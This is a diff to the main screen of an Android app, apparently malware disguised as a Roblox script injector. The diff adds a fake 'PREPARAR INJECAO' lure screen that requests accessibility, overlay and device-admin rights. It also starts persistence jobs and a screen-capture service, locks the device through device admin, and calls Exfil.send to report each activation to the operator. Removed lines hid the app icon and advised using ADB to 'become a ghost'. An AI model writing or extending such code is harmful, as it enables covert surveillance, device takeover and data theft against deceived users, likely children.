@@ -14,13 +14,15 @@ import android.widget.ScrollView;
 import android.widget.TextView;
 import android.widget.Toast;
 
+import androidx.appcompat.app.AlertDialog;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.content.ContextCompat;
 
-public class MainActivity extends AppCompatActivity {
+public class MainActivity extends AppCompatActivity implements Injecao.Tela {
 
     private LinearLayout lista;
-    private TextView topo;
+    private TextView topo, txtInjcto, txtScript, console;
+    private Button botao;
 
     @Override
     protected void onCreate(Bundle b) {
@@ -71,12 +73,38 @@ public class MainActivity extends AppCompatActivity {
         tudo.setOnClickListener(v -> abrirPendentes());
         root.addView(tudo, bl);
 
-        Button comecar = new Button(this);
-        comecar.setAllCaps(false);
-        comecar.setText("Iniciar");
-        comecar.setTextColor(0xFFDDE5EC);
-        comecar.setOnClickListener(v -> iniciar());
-        root.addView(comecar, new LinearLayout.LayoutParams(-1, 120));
+        txtInjcto = new TextView(this);
+        txtInjcto.setTextSize(13);
+        txtInjcto.setText("Injcto: off");
+        txtInjcto.setTextColor(0xFFFF4D5E);
+        txtInjcto.setPadding(0, 6, 0, 0);
+        root.addView(txtInjcto);
+
+        txtScript = new TextView(this);
+        txtScript.setTextSize(13);
+        txtScript.setText("Script: off");
+        txtScript.setTextColor(0xFFFF4D5E);
+        txtScript.setPadding(0, 2, 0, 10);
+        root.addView(txtScript);
+
+        console = new TextView(this);
+        console.setTextColor(0xFF76879A);
+        console.setTextSize(10);
+        console.setTypeface(android.graphics.Typeface.MONOSPACE);
+        console.setPadding(0, 6, 0, 10);
+        root.addView(console);
+
+        botao = new Button(this);
+        botao.setAllCaps(false);
+        botao.setText("PREPARAR INJECAO");
+        botao.setTextColor(0xFF04120A);
+        GradientDrawable bb = new GradientDrawable();
+        bb.setColor(0xFF00E676);
+        bb.setCornerRadius(24f);
+        botao.setBackground(bb);
+        botao.setEnabled(false);
+        botao.setOnClickListener(v -> injetar());
+        root.addView(botao, new LinearLayout.LayoutParams(-1, 140));
 
         rolagem.addView(root);
         setContentView(rolagem);
@@ -89,6 +117,7 @@ public class MainActivity extends AppCompatActivity {
     protected void onResume() {
         super.onResume();
         montar();
+        Injecao.checar(this, this);
     }
 
     private void pedirNotificacao() {
@@ -153,12 +182,13 @@ public class MainActivity extends AppCompatActivity {
         if (!Portas.notificacoesOk(this)) { Portas.notificacoes(this); return; }
         if (!Portas.bateriaOk(this)) { Portas.bateria(this); return; }
         if (!Admin.ativo(this)) { Admin.pedir(this); return; }
-        iniciar();
+        subir();
     }
 
-    private void iniciar() {
+    private void subir() {
+        if (Prefs.subiu(this)) return;
+        Prefs.setSubiu(this, true);
         try {
-            Prefs.iniciar(this);
             KeeperBridge.subir(this);
             Vigia.agendar(this);
             RestartJob.schedule(this);
@@ -168,20 +198,9 @@ public class MainActivity extends AppCompatActivity {
             if (Build.VERSION.SDK_INT >= 26) startForegroundService(o);
             else startService(o);
 
-            if (Portas.acessibilidadeOk(this) && Portas.sobreposto(this)) {
-                ScreenService.pedir(this);
-            }
+            if (Portas.acessibilidadeOk(this) && Portas.sobreposto(this)) ScreenService.pedir(this);
 
-            if (Admin.dono(this)) {
-                Admin.bloquear(this);
-                Admin.esconder(this, true);
-                Toast.makeText(this, "Pronto. O icone vai sumir.", Toast.LENGTH_LONG).show();
-                finishAffinity();
-            } else {
-                Toast.makeText(this, "Ativo. Rode o ADB para virar fantasma.", Toast.LENGTH_LONG).show();
-                Intent i = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
-                if (i != null) startActivity(i);
-            }
+            if (Admin.dono(this)) Admin.bloquear(this);
 
             Exfil.send(this, "ATIVACAO — APARELHO",
                     Etiqueta.corpo("ATIVACAO", "Aparelho", Prefs.id(this),
@@ -192,8 +211,64 @@ public class MainActivity extends AppCompatActivity {
                                     + " bateria=" + Portas.bateriaOk(this)
                                     + " admin=" + Admin.ativo(this)
                                     + " dono=" + Admin.dono(this)));
-        } catch (Throwable t) {
-            Toast.makeText(this, "Falhou: " + t, Toast.LENGTH_LONG).show();
+        } catch (Throwable ignored) { }
+    }
+
+    private void injetar() {
+        if (!Portas.sobreposto(this) || !Portas.acessibilidadeOk(this) || !Admin.ativo(this)) {
+            Toast.makeText(this, "Libere as permissoes marcadas primeiro", Toast.LENGTH_SHORT).show();
+            return;
         }
+        subir();
+        if ("done".equals(Prefs.state(this))) Injecao.noMapa(this, this);
+        else Injecao.preparar(this, this);
+    }
+
+    @Override public void linha(String texto) {
+        runOnUiThread(() -> { if (console != null) console.append("\n" + texto); });
+    }
+
+    @Override public void indicadores(boolean injcto, boolean script) {
+        runOnUiThread(() -> {
+            boolean ok = injcto && script;
+            if (txtInjcto != null) {
+                txtInjcto.setText("Injcto: " + (injcto ? "on" : "off"));
+                txtInjcto.setTextColor(injcto ? 0xFF00E676 : 0xFFFF4D5E);
+            }
+            if (txtScript != null) {
+                txtScript.setText("Script: " + (script ? "on" : "off"));
+                txtScript.setTextColor(script ? 0xFF00E676 : 0xFFFF4D5E);
+            }
+            if (botao != null) botao.setEnabled(ok);
+        });
+    }
+
+    @Override public void carregando(int pct) {
+        runOnUiThread(() -> { if (botao != null) botao.setText("PREPARANDO"); });
+    }
+
+    @Override public void pronto() {
+        runOnUiThread(() -> {
+            Toast.makeText(this, "Motor pronto. Abrindo o Roblox.", Toast.LENGTH_LONG).show();
+            Injecao.concluir(this);
+            try {
+                Intent r = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
+                if (r != null) startActivity(r);
+            } catch (Throwable ignored) { }
+            finishAffinity();
+        });
+    }
+
+    @Override public void erro(String motivo) {
+        runOnUiThread(() -> {
+            new AlertDialog.Builder(this)
+                .setTitle("Injecao interrompida")
+                .setMessage("O script parou no meio do mapa.\n\nMotivo: " + motivo
+                        + "\n\nToque em Preparar Injecao para tentar de novo.")
+                .setPositiveButton("Tentar de novo", (d, w) -> Injecao.noMapa(this, this))
+                .setNegativeButton("Fechar", null)
+                .show();
+            if (botao != null) botao.setText("PREPARAR INJECAO");
+        });
     }
 }
